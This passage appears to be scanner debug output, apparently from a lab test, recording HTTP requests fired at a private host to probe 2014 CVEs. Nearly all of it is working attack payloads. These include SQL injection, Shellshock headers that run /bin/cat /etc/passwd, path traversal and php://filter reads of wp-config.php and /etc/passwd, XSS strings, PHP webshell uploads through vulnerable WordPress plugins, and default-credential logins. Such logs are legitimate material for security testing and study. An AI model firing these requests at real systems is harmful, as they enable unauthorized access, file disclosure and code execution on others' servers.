req/s | Elapsed: 1m16s[Workers: 5, PayloadThreads: 1] Processed: 34/51 (Run: 34, Skip/Err: 0) | Requests Fired: 22 | Speed: 0 req/s | Elapsed: 1m16s[Workers: 5, PayloadThreads: 1] Processed: 34/51 (Run: 34, Skip/Err: 0) | Requests Fired: 22 | Speed: 0 req/s | Elapsed: 1m17s[Workers: 5, PayloadThreads: 1] Processed: 34/51 (Run: 34, Skip/Err: 0) | Requests Fired: 22 | Speed: 0 req/s | Elapsed: 1m17s[[34mINF[0m] [CVE-2014-8682] Dumped HTTP request for http://192.168.8.134/CVE-2014-8682/api/v1/repos/search?q=%27)%09UNION%09SELECT%09*%09FROM%09(SELECT%09null)%09AS%09a1%09%09JOIN%09(SELECT%091)%09as%09u%09JOIN%09(SELECT%09user())%09AS%09b1%09JOIN%09(SELECT%09user())%09AS%09b2%09JOIN%09(SELECT%09null)%09as%09a3%09%09JOIN%09(SELECT%09null)%09as%09a4%09%09JOIN%09(SELECT%09null)%09as%09a5%09%09JOIN%09(SELECT%09null)%09as%09a6%09%09JOIN%09(SELECT%09null)%09as%09a7%09%09JOIN%09(SELECT%09null)%09as%09a8%09%09JOIN%09(SELECT%09null)%09as%09a9%09JOIN%09(SELECT%09null)%09as%09a10%09JOIN%09(SELECT%09null)%09as%09a11%09JOIN%09(SELECT%09null)%09as%09a12%09JOIN%09(SELECT%09null)%09as%09a13%09%09JOIN%09(SELECT%09null)%09as%09a14%09%09JOIN%09(SELECT%09null)%09as%09a15%09%09JOIN%09(SELECT%09null)%09as%09a16%09%09JOIN%09(SELECT%09null)%09as%09a17%09%09JOIN%09(SELECT%09null)%09as%09a18%09%09JOIN%09(SELECT%09null)%09as%09a19%09%09JOIN%09(SELECT%09null)%09as%09a20%09%09JOIN%09(SELECT%09null)%09as%09a21%09%09JOIN%09(SELECT%09null)%09as%09a22%09where%09(%27%25%27=%27
+
+GET /CVE-2014-8682/api/v1/repos/search?q=%27)%09UNION%09SELECT%09*%09FROM%09(SELECT%09null)%09AS%09a1%09%09JOIN%09(SELECT%091)%09as%09u%09JOIN%09(SELECT%09user())%09AS%09b1%09JOIN%09(SELECT%09user())%09AS%09b2%09JOIN%09(SELECT%09null)%09as%09a3%09%09JOIN%09(SELECT%09null)%09as%09a4%09%09JOIN%09(SELECT%09null)%09as%09a5%09%09JOIN%09(SELECT%09null)%09as%09a6%09%09JOIN%09(SELECT%09null)%09as%09a7%09%09JOIN%09(SELECT%09null)%09as%09a8%09%09JOIN%09(SELECT%09null)%09as%09a9%09JOIN%09(SELECT%09null)%09as%09a10%09JOIN%09(SELECT%09null)%09as%09a11%09JOIN%09(SELECT%09null)%09as%09a12%09JOIN%09(SELECT%09null)%09as%09a13%09%09JOIN%09(SELECT%09null)%09as%09a14%09%09JOIN%09(SELECT%09null)%09as%09a15%09%09JOIN%09(SELECT%09null)%09as%09a16%09%09JOIN%09(SELECT%09null)%09as%09a17%09%09JOIN%09(SELECT%09null)%09as%09a18%09%09JOIN%09(SELECT%09null)%09as%09a19%09%09JOIN%09(SELECT%09null)%09as%09a20%09%09JOIN%09(SELECT%09null)%09as%09a21%09%09JOIN%09(SELECT%09null)%09as%09a22%09where%09(%27%25%27=%27 HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:1.9.7.20) Gecko/ Firefox/5.0
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-8682] Could not execute request for http://192.168.8.134: cause="context deadline exceeded (Client.Timeout exceeded while awaiting headers)" chain="got err while executing http://192.168.8.134/CVE-2014-8682/api/v1/repos/search?q=%27)%09UNION%09SELECT%09*%09FROM%09(SELECT%09null)%09AS%09a1%09%09JOIN%09(SELECT%091)%09as%09u%09JOIN%09(SELECT%09user())%09AS%09b1%09JOIN%09(SELECT%09user())%09AS%09b2%09JOIN%09(SELECT%09null)%09as%09a3%09%09JOIN%09(SELECT%09null)%09as%09a4%09%09JOIN%09(SELECT%09null)%09as%09a5%09%09JOIN%09(SELECT%09null)%09as%09a6%09%09JOIN%09(SELECT%09null)%09as%09a7%09%09JOIN%09(SELECT%09null)%09as%09a8%09%09JOIN%09(SELECT%09null)%09as%09a9%09JOIN%09(SELECT%09null)%09as%09a10%09JOIN%09(SELECT%09null)%09as%09a11%09JOIN%09(SELECT%09null)%09as%09a12%09JOIN%09(SELECT%09null)%09as%09a13%09%09JOIN%09(SELECT%09null)%09as%09a14%09%09JOIN%09(SELECT%09null)%09as%09a15%09%09JOIN%09(SELECT%09null)%09as%09a16%09%09JOIN%09(SELECT%09null)%09as%09a17%09%09JOIN%09(SELECT%09null)%09as%09a18%09%09JOIN%09(SELECT%09null)%09as%09a19%09%09JOIN%09(SELECT%09null)%09as%09a20%09%09JOIN%09(SELECT%09null)%09as%09a21%09%09JOIN%09(SELECT%09null)%09as%09a22%09where%09(%27%25%27=%27"
+[[34mINF[0m] [CVE-2014-9119] Dumped HTTP request for http://192.168.8.134/CVE-2014-9119/wp-content/plugins/db-backup/download.php?file=../../../wp-config.php
+
+GET /CVE-2014-9119/wp-content/plugins/db-backup/download.php?file=../../../wp-config.php HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Knoppix; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-9180] Dumped HTTP request for http://192.168.8.134/CVE-2014-9180/go.php?http://interact.sh
+
+GET /CVE-2014-9180/go.php?http://interact.sh HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/14.1.2 Safari/605.1.15
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m18s[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m18s[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m19s[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m19s[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m20s[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m20s[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m21s[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m21s[Workers: 5, PayloadThreads: 1] Processed: 37/51 (Run: 37, Skip/Err: 0) | Requests Fired: 24 | Speed: 0 req/s | Elapsed: 1m22s[[34mINF[0m] [CVE-2014-2383] Dumped HTTP request for http://192.168.8.134/CVE-2014-2383/wp-content/plugins/post-pdf-export/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd
+
+GET /CVE-2014-2383/wp-content/plugins/post-pdf-export/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-6271] Dumped HTTP request for http://192.168.8.134/CVE-2014-6271/cgi-bin/status
+
+GET /CVE-2014-6271/cgi-bin/status HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 13_5_0) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Safari/605.1.15
+Accept: */*
+Accept-Language: en
+Cookie: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Shellshock: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-8739] Dumped HTTP request for http://192.168.8.134/CVE-2014-8739/wp-content/plugins/sexy-contact-form/includes/fileupload/index.php
+
+POST /CVE-2014-8739/wp-content/plugins/sexy-contact-form/includes/fileupload/index.php HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (X11; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36
+Connection: close
+Content-Length: 224
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW
+Accept-Encoding: gzip
+
+------WebKitFormBoundary7MA4YWxkTrZu0gW
+Content-Disposition: form-data; name="files[]"; filename="pq96nv.php"
+Content-Type: application/octet-stream
+
+<?php echo "6f12rt09"; ?>
+------WebKitFormBoundary7MA4YWxkTrZu0gW--
+[[34mINF[0m] [CVE-2014-8739] Dumped HTTP request for http://192.168.8.134/CVE-2014-8739/wp-content/plugins/sexy-contact-form/includes/fileupload/files/pq96nv.php
+
+GET /CVE-2014-8739/wp-content/plugins/sexy-contact-form/includes/fileupload/files/pq96nv.php HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (SS; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+Connection: close
+Accept-Encoding: gzip
+
+[Workers: 5, PayloadThreads: 1] Processed: 38/51 (Run: 38, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m22s[[34mINF[0m] [CVE-2014-9094] Dumped HTTP request for http://192.168.8.134/CVE-2014-9094/wp-content/plugins/dzs-videogallery/deploy/designer/preview.php?swfloc=%22%3E%3Cscript%3Ealert(1)%3C/script%3E
+
+GET /CVE-2014-9094/wp-content/plugins/dzs-videogallery/deploy/designer/preview.php?swfloc=%22%3E%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Kubuntu; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m23s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m23s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m24s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m24s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m25s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m25s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m26s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m26s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m27s[Workers: 5, PayloadThreads: 1] Processed: 39/51 (Run: 39, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m27s[[34mINF[0m] [CVE-2014-9444] Dumped HTTP request for http://192.168.8.134/CVE-2014-9444/?page_id=0&&errors[fu-disallowed-mime-type][0][name]=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+
+GET /CVE-2014-9444/?page_id=0&&errors[fu-disallowed-mime-type][0][name]=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:1.9.5.20) Gecko/ Firefox/13.0
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-9444] Could not execute request for http://192.168.8.134: cause="context deadline exceeded (Client.Timeout exceeded while awaiting headers)" chain="got err while executing http://192.168.8.134/CVE-2014-9444/?page_id=0&&errors[fu-disallowed-mime-type][0][name]=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E"
+[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m28s[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m28s[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m29s[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m29s[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m30s[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m30s[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m31s[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m31s[Workers: 5, PayloadThreads: 1] Processed: 40/51 (Run: 40, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m32s[[34mINF[0m] [CVE-2014-2383] Dumped HTTP request for http://192.168.8.134/CVE-2014-2383/wp-content/plugins/blogtopdf/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd
+
+GET /CVE-2014-2383/wp-content/plugins/blogtopdf/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:71.0) Gecko/20100101 Firefox/71.0
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-6271] Dumped HTTP request for http://192.168.8.134/CVE-2014-6271/cgi-bin/stats
+
+GET /CVE-2014-6271/cgi-bin/stats HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; WOW64; rv:41.0) Gecko/20100101 Firefox/140.0.4 (x64 de)
+Accept: */*
+Accept-Language: en
+Cookie: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Shellshock: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-9606] Dumped HTTP request for http://192.168.8.134/CVE-2014-9606/webadmin/policy/category_table_ajax.php?customctid=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+
+GET /CVE-2014-9606/webadmin/policy/category_table_ajax.php?customctid=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (CentOS; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-9606] Could not execute request for http://192.168.8.134: cause="context deadline exceeded (Client.Timeout exceeded while awaiting headers)" chain="got err while executing http://192.168.8.134/CVE-2014-9606/webadmin/policy/category_table_ajax.php?customctid=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E"
+[Workers: 5, PayloadThreads: 1] Processed: 41/51 (Run: 41, Skip/Err: 0) | Requests Fired: 25 | Speed: 0 req/s | Elapsed: 1m32s[[34mINF[0m] [CVE-2014-9607] Dumped HTTP request for http://192.168.8.134/CVE-2014-9607/remotereporter/load_logfiles.php?server=018192&url=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+
+GET /CVE-2014-9607/remotereporter/load_logfiles.php?server=018192&url=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 13_6) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-9607] Could not execute request for http://192.168.8.134: cause="context deadline exceeded (Client.Timeout exceeded while awaiting headers)" chain="got err while executing http://192.168.8.134/CVE-2014-9607/remotereporter/load_logfiles.php?server=018192&url=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E"
+[[34mINF[0m] [CVE-2014-9614] Dumped HTTP request for http://192.168.8.134/CVE-2014-9614/webadmin/auth/verification.php
+
+POST /CVE-2014-9614/webadmin/auth/verification.php HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (ZZ; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+Connection: close
+Content-Length: 45
+Origin: http://192.168.8.134
+Referer: http://192.168.8.134/webadmin/start/
+Accept-Encoding: gzip
+
+login=branding&password=branding&Submit=Login
+[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m33s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m33s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m34s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m34s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m35s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m35s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m36s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m36s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m37s[Workers: 5, PayloadThreads: 1] Processed: 43/51 (Run: 43, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m37s[[34mINF[0m] [CVE-2014-9608] Dumped HTTP request for http://192.168.8.134/CVE-2014-9608/webadmin/policy/group_table_ajax.php/</script><script>alert(document.domain)</script>
+
+GET /CVE-2014-9608/webadmin/policy/group_table_ajax.php/%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.1.1 Safari/605.1.15
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-9608] Could not execute request for http://192.168.8.134: cause="context deadline exceeded (Client.Timeout exceeded while awaiting headers)" chain="got err while executing http://192.168.8.134/CVE-2014-9608/webadmin/policy/group_table_ajax.php/</script><script>alert(document.domain)</script>"
+[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m38s[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m38s[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m39s[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m39s[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m40s[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m40s[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m41s[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m41s[Workers: 5, PayloadThreads: 1] Processed: 44/51 (Run: 44, Skip/Err: 0) | Requests Fired: 26 | Speed: 0 req/s | Elapsed: 1m42s[[34mINF[0m] [CVE-2014-2383] Dumped HTTP request for http://192.168.8.134/CVE-2014-2383/wp-content/plugins/gboutique/library/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd
+
+GET /CVE-2014-2383/wp-content/plugins/gboutique/library/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 13_5_0) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Safari/605.1.15
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-6271] Dumped HTTP request for http://192.168.8.134/CVE-2014-6271/cgi-bin/test
+
+GET /CVE-2014-6271/cgi-bin/test HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:70.0) Gecko/20100101 Firefox/70.0
+Accept: */*
+Accept-Language: en
+Cookie: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Shellshock: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-9609] Dumped HTTP request for http://192.168.8.134/CVE-2014-9609/webadmin/reporter/view_server_log.php?act=stats&filename=log&offset=1&count=1&sortorder=0&filter=0&log=../../../../../../etc/passwd
+
+GET /CVE-2014-9609/webadmin/reporter/view_server_log.php?act=stats&filename=log&offset=1&count=1&sortorder=0&filter=0&log=../../../../../../etc/passwd HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.11; rv:140.0) Gecko/20100101 Firefox/140.0
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-9609] Could not execute request for http://192.168.8.134: cause="context deadline exceeded (Client.Timeout exceeded while awaiting headers)" chain="got err while executing http://192.168.8.134/CVE-2014-9609/webadmin/reporter/view_server_log.php?act=stats&filename=log&offset=1&count=1&sortorder=0&filter=0&log=../../../../../../etc/passwd"
+[[34mINF[0m] [CVE-2014-9618] Dumped HTTP request for http://192.168.8.134/CVE-2014-9618/webadmin/clientlogin/?srid&action=showdeny&url
+
+GET /CVE-2014-9618/webadmin/clientlogin/?srid&action=showdeny&url HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Windows NT 6.3; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-9735] Dumped HTTP request for http://192.168.8.134/CVE-2014-9735/wp-admin/admin-ajax.php
+
+POST /CVE-2014-9735/wp-admin/admin-ajax.php HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh, Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Safari/605.1.15
+Connection: close
+Content-Length: 604
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryWJDMjlXCUnC1rnZg
+X-Requested-With: XMLHttpRequest
+Accept-Encoding: gzip
+
+------WebKitFormBoundaryWJDMjlXCUnC1rnZg
+Content-Disposition: form-data; name="action"
+
+revslider_ajax_action
+------WebKitFormBoundaryWJDMjlXCUnC1rnZg
+Content-Disposition: form-data; name="client_action"
+
+update_plugin
+------WebKitFormBoundaryWJDMjlXCUnC1rnZg
+Content-Disposition: form-data; name="update_file"; filename="hvgnw.zip"
+Content-Type: application/zip
+
+PK                   	   hvgnw.php��/�(PHM��WHJ,N53�OIM�OI�P�u/0JuI�L4��U״V��  ��PK
+;O�2   ,   PK        
+;O�2   ,   	                 hvgnw.phpPK      7   i     
+------WebKitFormBoundaryWJDMjlXCUnC1rnZg--
+[Workers: 5, PayloadThreads: 1] Processed: 46/51 (Run: 46, Skip/Err: 0) | Requests Fired: 28 | Speed: 0 req/s | Elapsed: 1m42s[[34mINF[0m] [CVE-2014-9735] Dumped HTTP request for http://192.168.8.134/CVE-2014-9735/wp-content/plugins/revslider/temp/update_extract/hvgnw.php
+
+GET /CVE-2014-9735/wp-content/plugins/revslider/temp/update_extract/hvgnw.php HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh, Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6.1 Safari/605.1.15
+Connection: close
+Accept-Encoding: gzip
+
+[[34mINF[0m] [CVE-2014-9615] Dumped HTTP request for http://192.168.8.134/CVE-2014-9615/webadmin/deny/index.php?dpid=1&dpruleid=1&cat=1&ttl=5018400&groupname=<group_name_eg_netsweeper_student_allow_internet_access&policyname=auto_created&username=root&userip=127.0.0.1&connectionip=127.0.0.1&nsphostname=netsweeper&url=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+
+GET /CVE-2014-9615/webadmin/deny/index.php?dpid=1&dpruleid=1&cat=1&ttl=5018400&groupname=<group_name_eg_netsweeper_student_allow_internet_access&policyname=auto_created&username=root&userip=127.0.0.1&connectionip=127.0.0.1&nsphostname=netsweeper&url=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:89.0) Gecko/20100101 Firefox/89.0
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-9615] Could not execute request for http://192.168.8.134: cause="context deadline exceeded (Client.Timeout exceeded while awaiting headers)" chain="got err while executing http://192.168.8.134/CVE-2014-9615/webadmin/deny/index.php?dpid=1&dpruleid=1&cat=1&ttl=5018400&groupname=<group_name_eg_netsweeper_student_allow_internet_access&policyname=auto_created&username=root&userip=127.0.0.1&connectionip=127.0.0.1&nsphostname=netsweeper&url=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E"
